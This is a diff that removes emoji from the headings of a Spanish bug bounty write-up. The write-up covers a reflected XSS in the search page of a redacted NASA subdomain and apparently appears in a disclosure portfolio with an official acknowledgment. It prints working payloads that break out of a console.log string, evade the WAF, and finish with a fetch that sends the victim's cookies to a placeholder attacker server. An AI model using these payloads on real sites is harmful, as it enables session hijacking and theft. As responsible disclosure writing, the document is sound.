@@ -21,7 +21,7 @@ official_link: "https://bugcrowd.com/submissions/4b01725e-288b-4db5-a38c-1a37f82
   </div>
 
   <div class="bounty-content">
-    <h2>🔍 Búsqueda de cualquier cosa</h2>
+    <h2>Búsqueda de cualquier cosa</h2>
     <p>Como en cualquier programa de bug bounty, lo primero que hicimos fue usar la página como lo haría cualquier usuario normal. El campo de búsqueda destacó a primera vista, por lo que decidimos probarlo.</p>
     <pre><code>https://[REDACTED].nasa.gov/search.htm?search=pwn</code></pre>
     <p>Aquí es donde nos dimos cuenta de que el valor que estábamos agregando se reflejaba en el sitio web.</p>
@@ -30,14 +30,14 @@ official_link: "https://bugcrowd.com/submissions/4b01725e-288b-4db5-a38c-1a37f82
     <img src="/assets/images/4b01725e-288b-4db5-a38c-1a37f827d215/f4adceabac940d2709d032787a93236f.png" alt="Resultado de Búsqueda Normal">
 
     <hr>
-    <h2>🛡️ Etiqueta &lt;script&gt; deshabilitada</h2>
+    <h2>Etiqueta &lt;script&gt; deshabilitada</h2>
     <p>Realizamos algunas pruebas básicas que se llevan a cabo para intentar detectar ataques XSS:</p>
     <pre><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></pre>
     <p>Todo lo que obtuvimos fue que el Firewall de Aplicaciones Web (WAF) rechazó nuestras solicitudes ante el más mínimo signo de actividad maliciosa.</p>
     <img src="/assets/images/4b01725e-288b-4db5-a38c-1a37f827d215/546b2f225d101e29c3a618b41645a151.png" alt="Bloqueado por el WAF">
 
     <hr>
-    <h2>🔧 Cerrar la cadena de console.log de Javascript</h2>
+    <h2>Cerrar la cadena de console.log de Javascript</h2>
     <p>Basándonos en nuestro descubrimiento inicial, decidimos intentar cerrar <code>console.log()</code> para insertar código justo después de él utilizando el siguiente payload:</p>
     <pre><code>pwn');</code></pre>
     <p>Insertamos <code>')</code> inmediatamente después de una cadena de texto, que es lo que JavaScript necesitaba para cerrar <code>console.log()</code>. Sin embargo, el símbolo de punto y coma <code>;</code> no se mostraba.</p>
@@ -56,7 +56,7 @@ official_link: "https://bugcrowd.com/submissions/4b01725e-288b-4db5-a38c-1a37f82
     <img src="/assets/images/4b01725e-288b-4db5-a38c-1a37f827d215/8c14339a9b0347ef35e6369350a6964b.png" alt="Bypass del Punto y Coma">
 
     <hr>
-    <h2>💥 Primera Alerta (Funcionando)</h2>
+    <h2>Primera Alerta (Funcionando)</h2>
     <p>Aunque el WAF no aceptaba la etiqueta <code>&lt;script&gt;</code>, logramos que renderizara la etiqueta <code>&lt;/script&gt;</code>, lo cual fue suficiente para llevar a cabo un ataque XSS REFLEJADO.</p>
     <pre><code>pwn')%3balert(1)&lt;/script&gt;;//</code></pre>
     <img src="/assets/images/4b01725e-288b-4db5-a38c-1a37f827d215/077c7c91a0c356a8223587714c9805ac.png" alt="Alert 1">
@@ -76,24 +76,24 @@ official_link: "https://bugcrowd.com/submissions/4b01725e-288b-4db5-a38c-1a37f82
     <img src="/assets/images/4b01725e-288b-4db5-a38c-1a37f827d215/444b81920a1d001cbad4f1bdd1bf4e11.png" alt="Resultado de Document Cookie">
 
     <hr>
-    <h2>🚀 Exploit Final (Exfiltración de Cookies)</h2>
+    <h2>Exploit Final (Exfiltración de Cookies)</h2>
     <p>En lugar de ejecutar <code>alert</code>, ejecutamos <code>fetch</code> para enviar una solicitud a un servidor controlado por el atacante.</p>
     <pre><code>pwn');a=document;fetch('https://ATTACKER_SERVER/s='+a.cookie)&lt;/script&gt;//</code></pre>
     <img src="/assets/images/4b01725e-288b-4db5-a38c-1a37f827d215/4dbf4c3c830303dce1488a8522b68935.png" alt="Exploit Final">
     <img src="/assets/images/4b01725e-288b-4db5-a38c-1a37f827d215/85f2210c208a80164de2adf36e1cc284.png" alt="Petición de Exfiltración">
 
     <hr>
-    <h2>📜 Reconocimiento Oficial</h2>
+    <h2>Reconocimiento Oficial</h2>
     <div class="pdf-container">
       <iframe src="/assets/others/4b01725e-288b-4db5-a38c-1a37f827d215/acknowledgment.pdf#toolbar=0&navpanes=0&scrollbar=0" width="100%" height="100%" style="border: none;"></iframe>
     </div>
     
     <div style="text-align: center; margin-top: 1rem;">
-      <a href="/assets/others/4b01725e-288b-4db5-a38c-1a37f827d215/acknowledgment.pdf" class="lang-btn" target="_blank">📥 Descargar Carta Oficial (PDF)</a>
+      <a href="/assets/others/4b01725e-288b-4db5-a38c-1a37f827d215/acknowledgment.pdf" class="lang-btn" target="_blank">Descargar Carta Oficial (PDF)</a>
     </div>
 
     <hr>
-    <h2>🤝 Detalle de Colaboración</h2>
+    <h2>Detalle de Colaboración</h2>
     <p>Esta investigación fue realizada en un esfuerzo conjunto con los siguientes investigadores:</p>
     <div class="collab-grid">
       <div class="collab-card">
